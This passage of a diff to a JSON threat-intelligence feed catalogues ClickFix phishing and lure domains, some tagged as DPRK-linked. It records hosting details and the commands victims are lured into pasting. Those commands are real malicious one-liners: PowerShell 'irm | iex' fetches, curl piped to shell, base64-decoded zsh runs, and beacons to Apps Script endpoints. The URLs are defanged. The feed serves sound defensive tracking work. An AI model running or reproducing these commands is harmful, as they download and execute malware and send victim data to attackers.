+    "cmd.exe /c \"curl.exe -sL -d \"\"id=97f2c710-27e3-4522-ae5b-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.lpgnewsafrica.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-29T19%3A00%3A12.000Z\"\" -d \"\"lastShellAt=2026-11-29T19%3A00%3A12.000Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -187957,7 +187675,8 @@
    "lure_from": [
     "api.ipquery.io",
     "tdssecure.beer",
-    "browse-login.info"
+    "browse-login.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -237657,11 +237376,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'codes-veri[.]beer/[id]'|iex",
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/proliv2929' >/dev/null",
-    "(irm 'hxxps[:]//t-trustrest[.]com/proliv2929/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex"
+    "(irm 'hxxps[:]//t-trustrest[.]com/proliv2929/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
+    "codes-veri.beer",
     "t-trustrest.com",
     "xorados.com",
     "groverudder12.com",
@@ -240076,15 +239796,16 @@
    "actor": "dprk",
    "actor_link": "linked",
    "commands": [
-    "curl -sL -d \"id=e421597e-1da0-4680-bd06-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fpsychaideap.com%2F&os=Mac%2015&lastVisitAt=2026-11-27T03%3A21%3A37.988Z&lastShellAt=2026-11-27T03%3A21%3A37.988Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=7a2d6bb3-9b90-4996-8190-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fpsychaideap.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-27T02%3A52%3A36.400Z\"\" -d \"\"lastShellAt=2026-11-27T02%3A52%3A36.400Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=00f0aa91-06c7-4f4e-a042-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fpsychaideap.com%2F&os=Mac%2015&lastVisitAt=2026-11-29T19%3A12%3A34.537Z&lastShellAt=2026-11-29T19%3A12%3A34.537Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=d4142565-68fa-4257-8429-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fpsychaideap.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-29T18%3A59%3A25.121Z\"\" -d \"\"lastShellAt=2026-11-29T18%3A59%3A25.121Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
-    "browse-login.info"
+    "browse-login.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -241794,9 +241515,9 @@
    "actor": "dprk",
    "actor_link": "linked",
    "commands": [
-    "curl -sL -d \"id=d1fa901e-aa01-4894-bc14-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fqasimweaving.com%2F&os=Mac%2015&lastVisitAt=2026-11-27T03%3A21%3A44.546Z&lastShellAt=2026-11-27T03%3A21%3A44.546Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=f33e65d2-0dda-4b53-a1e5-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fqasimweaving.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-27T02%3A52%3A33.497Z\"\" -d \"\"lastShellAt=2026-11-27T02%3A52%3A33.497Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
+    "curl -sL -d \"id=05964aca-3769-430b-be1a-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fqasimweaving.com%2F&os=Mac%2015&lastVisitAt=2026-11-29T19%3A12%3A41.416Z&lastShellAt=2026-11-29T19%3A12%3A41.416Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=104463d6-5523-4a40-8364-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fqasimweaving.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-29T18%3A59%3A16.937Z\"\" -d \"\"lastShellAt=2026-11-29T18%3A59%3A16.937Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "softify.lat",
@@ -241805,7 +241526,8 @@
    "lure_from": [
     "api.ipquery.io",
     "tdssecure.beer",
-    "browse-login.info"
+    "browse-login.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -302357,68 +302079,6 @@
    ],
    "lure_from": [
     "interseq.at"
-   ]
-  },
-  {
-   "indicator": "tipcalculatorusa.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-10-31",
-   "last_seen": "2026-10-31",
-   "last_online": "2026-11-29",
-   "offline_since": null,
-   "url": "https://tipcalculatorusa.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.96.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "172.67.212.165",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-10-31"
-    },
-    {
-     "ip": "188.114.96.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-10-31"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "tipcalculatorusa.com",
-     "status": "online",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-10-31"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "echo '[encoded]' | base64 -d | zsh"
-   ],
-   "connects_to": [
-    "entitlementcheck.pro"
-   ],
-   "lure_from": [
-    "fudcomcheck.art",
-    "fcdnbovres.cc",
-    "ubbrobccheck20.cc",
-    "verifyidentrob01.cc",
-    "checkogosdfg33.cc",
-    "govrobczxc.cc"
    ]
   },
   {
